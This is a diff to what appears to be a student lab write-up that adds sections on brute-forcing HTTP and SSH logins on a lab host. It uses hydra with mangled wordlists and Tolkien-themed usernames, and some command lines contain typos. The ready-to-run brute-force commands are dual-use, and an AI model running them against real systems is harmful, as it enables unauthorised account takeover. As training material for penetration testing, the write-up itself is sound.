@@ -80,6 +80,37 @@ break down of the command - [source](https://www.kali.org/tools/rsmangler/):
 
 <img width="1192" height="467" alt="image" src="https://github.com/user-attachments/assets/8e78d350-5033-40db-a846-b3c651294fed"/>
 
-### password guessing
+### Cracking the HTTP password
+
+* brute force using hydra and the mangled txt files!
+
+
+`hydra -l pippin -P pippinMangled1.txt -t 4 http-post://10.0.5.21/admin`
+
+<img width="802" height="196" alt="image" src="https://github.com/user-attachments/assets/31b5bc44-a80a-463f-8768-c6fe16aa93cc" />
+
+`hydra -l bilbo -P bilboMangled1.txt -t 4 http-post://10.0.5.21/admin`
+
+<img width="795" height="186" alt="image" src="https://github.com/user-attachments/assets/a28d5a58-da43-4591-aac4-5ab80d125f85" />
+
+`hydra -l samewise -P samwiseMangled1.txt -t 4 http-post://10.0.5.21/admin`
+
+<img width="814" height="193" alt="image" src="https://github.com/user-attachments/assets/36338cd7-b393-4d93-b595-16ec4addee90" />
+
+
+frodo's password did not work!
+
+### Cracking the SSH password 
+
+* using information on the website, search using firstname.lastname
+
+`hydra -l peregrin.took -P pippinMangled1.txt 10.0.5.21 -t 4 ssh`
+
+`hydra -l bilbo.baggins -P bilboMangled1.txt 10.0.5.21 -t 4 ssh`
+
+`hydra -l frodo.baggins took -P frodoMangled1.txt 10.0.5.21 -t 4 ssh`
+
+`hydra -l samwise.gamgee took -P samewiseMangled1.txt 10.0.5.21 -t 4 ssh`
+
 
 
